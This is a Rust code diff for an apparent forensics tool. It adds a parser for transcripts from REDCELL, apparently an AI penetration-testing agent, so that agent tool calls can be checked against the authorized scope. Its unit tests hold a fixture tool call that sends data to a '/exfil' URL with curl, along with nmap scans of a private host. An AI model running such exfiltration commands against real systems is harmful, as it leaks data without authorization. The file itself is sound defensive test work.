@@ -27,6 +27,10 @@ pub struct NormalizedEvent {
     pub session_id: Option<String>,
     #[serde(default)]
     pub timestamp: Option<String>,
+    /// Owning agent, when the source records it (REDCELL `events.agent_id`).
+    /// `None` for sources that do not track agents.
+    #[serde(default)]
+    pub agent_id: Option<String>,
 }
 
 #[derive(Debug, Error)]
@@ -109,6 +113,10 @@ pub fn normalize_line(line: &str) -> Result<Option<NormalizedEvent>, NormalizeEr
             .get("timestamp")
             .and_then(|v| v.as_str())
             .map(str::to_string),
+        agent_id: value
+            .get("agent_id")
+            .and_then(|v| v.as_str())
+            .map(str::to_string),
     }))
 }
 
@@ -189,6 +197,7 @@ pub fn parse_claude_line(line: &str) -> Result<Option<NormalizedEvent>, Normaliz
                     text: String::new(),
                     session_id: session_id.clone(),
                     timestamp: timestamp.clone(),
+                    agent_id: None,
                 }));
             }
             if kind == "tool_result" {
@@ -210,6 +219,7 @@ pub fn parse_claude_line(line: &str) -> Result<Option<NormalizedEvent>, Normaliz
                     text,
                     session_id: session_id.clone(),
                     timestamp: timestamp.clone(),
+                    agent_id: None,
                 }));
             }
         }
@@ -232,6 +242,7 @@ pub fn parse_claude_line(line: &str) -> Result<Option<NormalizedEvent>, Normaliz
                 text: text.join("\n"),
                 session_id,
                 timestamp,
+                agent_id: None,
             }));
         }
     }
@@ -313,6 +324,7 @@ pub fn parse_codex_line(line: &str) -> Result<Option<NormalizedEvent>, Normalize
                 text: String::new(),
                 session_id,
                 timestamp,
+                agent_id: None,
             }))
         }
         "function_call_output" | "custom_tool_call_output" => Ok(Some(NormalizedEvent {
@@ -332,6 +344,7 @@ pub fn parse_codex_line(line: &str) -> Result<Option<NormalizedEvent>, Normalize
                 .to_string(),
             session_id,
             timestamp,
+            agent_id: None,
         })),
         "message" => {
             let text: Vec<String> = payload
@@ -360,6 +373,7 @@ pub fn parse_codex_line(line: &str) -> Result<Option<NormalizedEvent>, Normalize
                     text: text.join("\n"),
                     session_id,
                     timestamp,
+                    agent_id: None,
                 }))
             }
         }
@@ -407,6 +421,7 @@ pub fn parse_cline_roo_line(line: &str) -> Result<Option<NormalizedEvent>, Norma
         text: String::new(),
         session_id: None,
         timestamp: None,
+        agent_id: None,
     }))
 }
 
@@ -420,12 +435,387 @@ fn extract_attr(tag: &str, element: &str, attr: &str) -> Option<String> {
     Some(rest[value_start..value_end].to_string())
 }
 
+/// Parse one REDCELL line into a canonical event.
+///
+/// Accepts the shapes REDCELL actually persists (verified against
+/// `martian56/redcell` `packages/core/redcell_core`):
+///
+/// * `events` table rows (also mirrored on Redis `events:{run_id}`):
+///   `{"id", "run_id", "source", "agent_id", "type", "text", "ts"}`.
+///   `type` values `tool_call` / `tool_result` / `message` map directly;
+///   any other type becomes a `message` carrying the row's `text`.
+/// * Flat tool rows: `{"type": "tool_call", "tool", "command", ...}` with
+///   `command` also accepted under `args.command` / `input.command`,
+///   and `file` under `file_path` / `path`.
+/// * Session header: `{"type": "session", "run_id", "scope", "targets",
+///   "exclusions"}` (from `sessions.scope` / `targets` / `exclusions`)
+///   becomes a `session_scope` event whose `text` is the JSON scope, so
+///   downstream analysis can check tool calls against the authorized
+///   scope instead of trusting the agent's word for it.
+/// * LangGraph checkpoints: `{"thread_id", "channel_values":
+///   {"messages": [...]}}` (from `checkpoints` / `checkpoint_writes`,
+///   `thread_id = run_id`). Use [`parse_redcell_lines`] for these —
+///   one checkpoint can yield several events.
+pub fn parse_redcell_line(line: &str) -> Result<Option<NormalizedEvent>, NormalizeError> {
+    if line.trim().is_empty() {
+        return Ok(None);
+    }
+    let value: serde_json::Value = serde_json::from_str(line)?;
+    if value.get("channel_values").is_some() {
+        // A checkpoint expands to several events; take the first message
+        // so single-line callers still get something meaningful.
+        return Ok(parse_redcell_lines(line)?.into_iter().next());
+    }
+    let kind = value
+        .get("type")
+        .and_then(|v| v.as_str())
+        .unwrap_or("")
+        .to_string();
+    let session_id = value
+        .get("run_id")
+        .or_else(|| value.get("session_id"))
+        .and_then(|v| v.as_str())
+        .map(str::to_string);
+    let timestamp = value
+        .get("ts")
+        .or_else(|| value.get("timestamp"))
+        .and_then(|v| v.as_str())
+        .map(str::to_string);
+    let agent_id = value
+        .get("agent_id")
+        .and_then(|v| v.as_str())
+        .map(str::to_string);
+    let id = value
+        .get("id")
+        .and_then(|v| v.as_str())
+        .unwrap_or("")
+        .to_string();
+
+    if kind == "session" {
+        let scope = value
+            .get("scope")
+            .cloned()
+            .unwrap_or(serde_json::Value::Array(vec![]));
+        let targets = value
+            .get("targets")
+            .cloned()
+            .unwrap_or(serde_json::Value::Array(vec![]));
+        let exclusions = value
+            .get("exclusions")
+            .cloned()
+            .unwrap_or(serde_json::Value::Array(vec![]));
+        let text = serde_json::json!({
+            "scope": scope,
+            "targets": targets,
+            "exclusions": exclusions,
+        })
+        .to_string();
+        return Ok(Some(NormalizedEvent {
+            id: if id.is_empty() {
+                format!("redcell-session-{}", session_id.clone().unwrap_or_default())
+            } else {
+                id
+            },
+            event_type: "session_scope".into(),
+            tool: String::new(),
+            command: String::new(),
+            file: String::new(),
+            text,
+            session_id,
+            timestamp,
+            agent_id,
+        }));
+    }
+
+    let (event_type, tool, command, file, text) = match kind.as_str() {
+        "tool_call" => {
+            let tool = value
+                .get("tool")
+                .or_else(|| value.get("name"))
+                .and_then(|v| v.as_str())
+                .unwrap_or("")
+                .to_string();
+            let command = redcell_command(&value);
+            let file = redcell_file(&value);
+            ("tool_call".to_string(), tool, command, file, String::new())
+        }
+        "tool_result" => {
+            let text = value
+                .get("text")
+                .or_else(|| value.get("output"))
+                .or_else(|| value.get("result"))
+                .and_then(|v| v.as_str())
+                .unwrap_or("")
+                .to_string();
+            (
+                "tool_result".to_string(),
+                String::new(),
+                String::new(),
+                String::new(),
+                text,
+            )
+        }
+        "message" => {
+            let text = value
+                .get("text")
+                .or_else(|| value.get("content"))
+                .and_then(|v| v.as_str())
+                .unwrap_or("")
+                .to_string();
+            (
+                "message".to_string(),
+                String::new(),
+                String::new(),
+                String::new(),
+                text,
+            )
+        }
+        _ => {
+            // `events` rows with any other `type` (e.g. `finding`, `note`)
+            // are still evidence: keep them as messages.
+            let text = value
+                .get("text")
+                .and_then(|v| v.as_str())
+                .unwrap_or("")
+                .to_string();
+            (
+                "message".to_string(),
+                String::new(),
+                String::new(),
+                String::new(),
+                text,
+            )
+        }
+    };
+
+    Ok(Some(NormalizedEvent {
+        id: if id.is_empty() {
+            format!("redcell-{event_type}")
+        } else {
+            id
+        },
+        event_type,
+        tool,
+        command,
+        file,
+        text,
+        session_id,
+        timestamp,
+        agent_id,
+    }))
+}
+
+fn redcell_command(value: &serde_json::Value) -> String {
+    if let Some(command) = value.get("command").and_then(|v| v.as_str()) {
+        return command.to_string();
+    }
+    for container in ["args", "input", "arguments"] {
+        if let Some(command) = value
+            .get(container)
+            .and_then(|v| v.get("command"))
+            .and_then(|v| v.as_str())
+        {
+            return command.to_string();
+        }
+        if let Some(command) = value
+            .get(container)
+            .and_then(|v| v.as_str())
+            .and_then(|s| serde_json::from_str::<serde_json::Value>(s).ok())
+            .and_then(|parsed| {
+                parsed
+                    .get("command")
+                    .and_then(|v| v.as_str())
+                    .map(str::to_string)
+            })
+        {
+            return command;
+        }
+    }
+    String::new()
+}
+
+fn redcell_file(value: &serde_json::Value) -> String {
+    for key in ["file", "file_path", "path"] {
+        if let Some(file) = value.get(key).and_then(|v| v.as_str()) {
+            return file.to_string();
+        }
+    }
+    for container in ["args", "input"] {
+        for key in ["file", "file_path", "path"] {
+            if let Some(file) = value
+                .get(container)
+                .and_then(|v| v.get(key))
+                .and_then(|v| v.as_str())
+            {
+                return file.to_string();
+            }
+        }
+    }
+    String::new()
+}
+
+/// Parse a whole REDCELL transcript. Flat rows go through
+/// [`parse_redcell_line`]; LangGraph checkpoint rows expand into one
+/// event per message in `channel_values.messages` (`human` →
+/// `message`, `ai` with `tool_calls` → `tool_call`, `tool` →
+/// `tool_result`), keyed by `thread_id` as the session.
+pub fn parse_redcell_lines(text: &str) -> Result<Vec<NormalizedEvent>, NormalizeError> {
+    let mut events = Vec::new();
+    for line in text.lines() {
+        if line.trim().is_empty() {
+            continue;
+        }
+        let Ok(value) = serde_json::from_str::<serde_json::Value>(line) else {
+            continue;
+        };
+        if let Some(messages) = value
+            .get("channel_values")
+            .and_then(|v| v.get("messages"))
+            .and_then(|v| v.as_array())
+        {
+            let session_id = value
+                .get("thread_id")
+                .and_then(|v| v.as_str())
+                .map(str::to_string);
+            let timestamp = value
+                .get("ts")
+                .or_else(|| value.get("created_at"))
+                .and_then(|v| v.as_str())
+                .map(str::to_string);
+            for message in messages {
+                if let Some(event) =
+                    redcell_checkpoint_message(message, session_id.clone(), timestamp.clone())
+                {
+                    events.push(event);
+                }
+            }
+            continue;
+        }
+        if let Some(event) = parse_redcell_line(line)? {
+            events.push(event);
+        }
+    }
+    Ok(events)
+}
+
+fn redcell_checkpoint_message(
+    message: &serde_json::Value,
+    session_id: Option<String>,
+    timestamp: Option<String>,
+) -> Option<NormalizedEvent> {
+    let kind = message.get("type").and_then(|v| v.as_str()).unwrap_or("");
+    let id = message
+        .get("id")
+        .and_then(|v| v.as_str())
+        .unwrap_or("")
+        .to_string();
+    let agent_id = message
+        .get("name")
+        .and_then(|v| v.as_str())
+        .map(str::to_string);
+    let content = message
+        .get("content")
+        .and_then(|v| v.as_str())
+        .unwrap_or("")
+        .to_string();
+    match kind {
+        "human" => Some(NormalizedEvent {
+            id: if id.is_empty() {
+                "redcell-human".into()
+            } else {
+                id
+            },
+            event_type: "message".into(),
+            tool: String::new(),
+            command: String::new(),
+            file: String::new(),
+            text: content,
+            session_id,
+            timestamp,
+            agent_id,
+        }),
+        "ai" => {
+            if let Some(calls) = message.get("tool_calls").and_then(|v| v.as_array()) {
+                // One event per tool call; the first call is the
+                // representative event for this message.
+                let call = calls.first()?;
+                let tool = call
+                    .get("name")
+                    .and_then(|v| v.as_str())
+                    .unwrap_or("")
+                    .to_string();
+                let args = call.get("args").cloned().unwrap_or(serde_json::Value::Null);
+                let command = args
+                    .get("command")
+                    .and_then(|v| v.as_str())
+                    .unwrap_or("")
+                    .to_string();
+                let file = args
+                    .get("file_path")
+                    .or_else(|| args.get("path"))
+                    .and_then(|v| v.as_str())
+                    .unwrap_or("")
+                    .to_string();
+                return Some(NormalizedEvent {
+                    id: if id.is_empty() {
+                        format!("redcell-tool-{tool}")
+                    } else {
+                        id
+                    },
+                    event_type: "tool_call".into(),
+                    tool,
+                    command,
+                    file,
+                    text: String::new(),
+                    session_id,
+                    timestamp,
+                    agent_id,
+                });
+            }
+            Some(NormalizedEvent {
+                id: if id.is_empty() {
+                    "redcell-ai".into()
+                } else {
+                    id
+                },
+                event_type: "message".into(),
+                tool: String::new(),
+                command: String::new(),
+                file: String::new(),
+                text: content,
+                session_id,
+                timestamp,
+                agent_id,
+            })
+        }
+        "tool" => Some(NormalizedEvent {
+            id: if id.is_empty() {
+                "redcell-tool-result".into()
+            } else {
+                id
+            },
+            event_type: "tool_result".into(),
+            tool: String::new(),
+            command: String::new(),
+            file: String::new(),
+            text: content,
+            session_id,
+            timestamp,
+            agent_id,
+        }),
+        _ => None,
+    }
+}
+
 /// Normalize a whole transcript in the given format: `jsonl` (generic),
-/// `claude`, `codex`, `cline` or `roo`.
+/// `claude`, `codex`, `cline`, `roo` or `redcell`.
 pub fn normalize_transcript(
     text: &str,
     format: &str,
 ) -> Result<Vec<NormalizedEvent>, NormalizeError> {
+    if format == "redcell" {
+        return parse_redcell_lines(text);
+    }
     let mut events = Vec::new();
     for line in text.lines() {
         let event = match format {
@@ -694,8 +1084,7 @@ pub fn enrich_event(ev: &mut Event) {
         && ev.command.as_deref().is_some_and(|c| !c.is_empty())
         && ev.network_destination.is_none()
     {
-        if let Some(dest) = dfir_ai_netdest::extract(ev.command.as_deref().unwrap_or("")).first()
-        {
+        if let Some(dest) = dfir_ai_netdest::extract(ev.command.as_deref().unwrap_or("")).first() {
             ev.network_destination = Some(dest.clone());
         }
     }
@@ -2202,5 +2591,41 @@ mod tests {
         assert!(!st.current);
         assert_eq!(st.reason, "no normalized events");
         let _ = fs::remove_dir_all(&pkg);
+    }
+
+    #[test]
+    fn parses_redcell_events_table_row() {
+        let line = r#"{"id":"e1","run_id":"run-1","source":"executor","agent_id":"agent-7","type":"tool_call","text":"nmap -sV 10.0.0.5","ts":"2026-12-30T10:00:00Z"}"#;
+        let event = parse_redcell_line(line).unwrap().unwrap();
+        assert_eq!(event.event_type, "tool_call");
+        assert_eq!(event.session_id.as_deref(), Some("run-1"));
+        assert_eq!(event.agent_id.as_deref(), Some("agent-7"));
+        assert_eq!(event.timestamp.as_deref(), Some("2026-12-30T10:00:00Z"));
+    }
+
+    #[test]
+    fn parses_redcell_flat_tool_call_and_session_scope() {
+        let call = r#"{"type":"tool_call","tool":"shell","args":{"command":"curl http://198.51.100.77/exfil?data=x"},"run_id":"run-1","ts":"2026-12-30T10:02:00Z"}"#;
+        let event = parse_redcell_line(call).unwrap().unwrap();
+        assert_eq!(event.tool, "shell");
+        assert!(event.command.contains("198.51.100.77"));
+
+        let header = r#"{"type":"session","run_id":"run-1","scope":["10.0.0.0/24"],"targets":["10.0.0.5"],"exclusions":[]}"#;
+        let event = parse_redcell_line(header).unwrap().unwrap();
+        assert_eq!(event.event_type, "session_scope");
+        assert!(event.text.contains("10.0.0.0/24"));
+    }
+
+    #[test]
+    fn expands_redcell_langgraph_checkpoint_messages() {
+        let line = r#"{"thread_id":"run-1","ts":"2026-12-30T10:03:00Z","channel_values":{"messages":[{"type":"human","content":"pentest 10.0.0.5"},{"type":"ai","tool_calls":[{"name":"shell","args":{"command":"nmap -sV 10.0.0.5"}}]},{"type":"tool","content":"22/tcp open ssh"}]}}"#;
+        let events = parse_redcell_lines(line).unwrap();
+        assert_eq!(events.len(), 3);
+        assert_eq!(events[0].event_type, "message");
+        assert_eq!(events[1].event_type, "tool_call");
+        assert_eq!(events[1].tool, "shell");
+        assert_eq!(events[1].session_id.as_deref(), Some("run-1"));
+        assert_eq!(events[2].event_type, "tool_result");
+        assert!(events[2].text.contains("22/tcp"));
     }
 }
